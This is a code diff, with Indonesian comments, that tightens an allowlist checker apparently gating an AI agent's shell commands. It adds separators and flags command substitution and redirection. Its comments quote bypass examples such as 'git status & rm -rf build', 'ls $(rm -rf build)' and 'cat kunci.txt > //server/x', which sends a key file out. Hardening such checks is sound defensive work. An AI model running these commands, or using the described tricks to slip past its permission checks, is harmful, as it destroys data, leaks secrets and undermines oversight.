@@ -40,7 +40,26 @@ PERINTAH_BEBAS = (
 
 # Pemisah perintah: kalau ada, tiap bagian diperiksa sendiri-sendiri supaya
 # "git status && rm -rf build" tidak lolos hanya karena diawali git status.
-_PEMISAH = re.compile(r"&&|\|\||[;|]")
+#
+# `&` tunggal dan baris baru ikut di sini. Keduanya pernah lolos: di cmd
+# Windows `a & b` menjalankan keduanya berurutan, di bash ia melatarbelakangkan
+# yang pertama lalu tetap menjalankan yang kedua — dan baris baru memisahkan
+# dua perintah utuh. "git status & rm -rf build" dulu dibaca sebagai satu
+# bagian yang diawali "git status", lalu diizinkan.
+_PEMISAH = re.compile(r"&&|\|\||[;|&\n\r]")
+
+# Bentuk yang membuat isi perintah tidak bisa dinilai dari awalan kalimatnya:
+#
+#   $( ) dan backtick  menjalankan perintah lain LEBIH DULU, jadi "ls $(rm -rf
+#                      build)" menghapus folder walau kalimatnya diawali "ls".
+#   ${ }               bisa dipakai menyamarkan perintah lewat pengembangan.
+#   > < >>             mengalihkan keluaran: "ls > penting.txt" menimpa berkas
+#                      itu, dan "cat kunci.txt > //server/x" mengirim isinya
+#                      keluar — padahal ls dan cat sendiri tidak merusak.
+#
+# Yang menentukan bahaya di sini bukan nama perintahnya, melainkan tanda ini.
+# Karena itu kehadirannya saja sudah cukup untuk bertanya.
+_TAK_BISA_DINILAI = re.compile(r"\$\(|\$\{|`|>|<")
 
 
 def _di_dalam(path_teks: str, proyek: Path) -> bool:
@@ -58,9 +77,26 @@ def _di_dalam(path_teks: str, proyek: Path) -> bool:
         return False          # tidak bisa diurai = jangan dianggap aman
 
 
+def _awalan_utuh(perintah: str, pola: str) -> bool:
+    """True kalau `pola` adalah kata awal yang utuh, bukan sekadar huruf awal.
+
+    Pencocokan awalan polos membuat `ls` di daftar bebas ikut membebaskan
+    `lsof`, `pytest` membebaskan `pytest-watch`, dan `dir` membebaskan `dirb`.
+    Semuanya perintah lain yang kebetulan berhuruf awal sama.
+    """
+    if not perintah.startswith(pola):
+        return False
+    if pola.endswith(" "):        # pola seperti "cat " sudah pasti kata utuh
+        return True
+    sisa = perintah[len(pola):]
+    return sisa == "" or sisa[0] in " \t"
+
+
 def _bagian_bebas(bagian: str) -> bool:
     b = bagian.strip().lower()
-    return bool(b) and b.startswith(PERINTAH_BEBAS)
+    if not b or _TAK_BISA_DINILAI.search(b):
+        return False
+    return any(_awalan_utuh(b, pola) for pola in PERINTAH_BEBAS)
 
 
 def periksa(tool: str, args: dict, proyek: Path) -> Keputusan:
